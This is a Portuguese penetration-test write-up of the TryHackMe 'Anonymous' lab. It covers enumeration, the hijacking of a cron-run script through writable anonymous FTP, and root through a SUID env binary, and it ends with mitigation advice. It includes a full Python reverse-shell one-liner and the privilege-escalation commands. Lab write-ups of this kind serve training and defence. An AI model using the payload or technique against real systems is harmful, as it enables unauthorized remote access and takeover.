@@ -1,0 +1,80 @@
+RELATÓRIO TÉCNICO DE PENETRATION TEST
+
+Alvo: Máquina "Anonymous" (TryHackMe)
+Analista: César
+Status: Comprometimento Total (Root) | Sala Concluída
+1. Resumo Executivo
+
+A exploração da máquina "Anonymous" foi bem-sucedida. O vetor de acesso inicial consistiu na exploração de má configuração no serviço FTP (acesso anônimo com permissão de escrita), permitindo o sequestro de um script de execução contínua (clean.sh). O escalonamento de privilégios para root foi alcançado abusando do bit SUID configurado incorretamente no binário /usr/bin/env.
+2. Reconhecimento e Enumeração (Recon)
+
+    Varredura Nmap:
+    Identificação de portas, serviços e execução de scripts padrões para detecção de vulnerabilidades e SO.
+    Bash
+
+nmap -sV -sC -A -oN Anon.txt <target-IP>
+
+Enumeração SMB:
+Foi mapeada a presença de vulnerabilidade SMBGhost. Realizada a listagem e conexão com mapeamentos de rede de forma anônima (Null Session).
+Bash
+
+    # Listar compartilhamentos
+    smbclient -L <IP ALVO> -N
+
+    # Conectar ao compartilhamento de imagens
+    smbclient //<IP>/pics -N
+
+    Enumeração FTP:
+    Acesso via Anonymous login confirmado. Arquivos do servidor foram baixados para análise local.
+
+3. Exploração e Acesso Inicial (Initial Access)
+
+A análise dos arquivos do FTP revelou o script clean.sh, que é executado regularmente pelo sistema alvo (provável cronjob).
+
+    Preparação do Listener:
+    Configuração do handler local para receber a conexão.
+    Bash
+
+nc -nlvp 1234
+
+Criação do Payload (Shell Reverso):
+O script clean.sh foi modificado localmente para incluir um One-Liner em Python visando a injeção do shell reverso:
+Bash
+
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("<MACHINE-IP>",1234));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+
+Delivery e Execução:
+O script modificado foi enviado ao servidor FTP sobrescrevendo o arquivo original.
+Bash
+
+    put clean.sh
+
+    Resultado: Ao ser acionado pela rotina do sistema alvo, o shell reverso foi estabelecido com sucesso e a primeira flag (user) foi capturada.
+
+4. Escalonamento de Privilégios (Privilege Escalation)
+
+Com o acesso de usuário restrito, iniciou-se a enumeração interna em busca de vetores de escalonamento.
+
+    Busca por SUID Binaries:
+    Pesquisa por arquivos que executam com privilégios de seu proprietário.
+    Bash
+
+find / -perm -u=s -type f 2>/dev/null
+
+Vetor Identificado: O binário /usr/bin/env possuía o bit SUID ativado indevidamente.
+
+Exploração SUID (GTFOBins):
+Execução direta do binário para invocar um shell privilegiado preservando as permissões (-p).
+Bash
+
+    /usr/bin/env /bin/sh -p
+
+    Resultado: Acesso root obtido. Máquina totalmente comprometida.
+
+Recomendações de Mitigação (Blue Team):
+
+    Desabilitar a permissão de escrita (write_enable=NO ou configurações de diretório) para usuários anônimos no FTP.
+
+    Revisar a permissão de arquivos executados por cronjobs para que apenas administradores possam alterá-los.
+
+    Remover o bit SUID do executável /usr/bin/env (chmod u-s /usr/bin/env).
